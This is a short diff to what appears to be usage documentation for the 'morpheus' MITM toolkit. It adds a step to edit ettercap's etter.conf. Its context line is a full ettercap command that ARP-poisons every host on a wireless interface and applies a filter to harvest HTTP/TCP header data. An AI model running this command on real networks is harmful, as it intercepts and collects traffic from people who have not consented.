@@ -157,6 +157,12 @@ https://github.com/r00t-3xp10it/morpheus/blob/master/bin/IG.sh
 
 <br />
 
+- **Config ettecap privs on etter.conf**
+
+      nano /etc/ettercap/etter.conf
+
+[pic](http://i66.tinypic.com/ejj3aw.png)
+
 - **Ettercap (ARP-poison) + Filter (IG.eft) + Auxiliary (IG.sh)**
 
       xterm -T "http tcp header info gathering" -geometry 109x27 -e "cd /root && ./IG.sh" & ettercap -T -Q -i wlan0 -F /root/IG.ef -M ARP /// ///
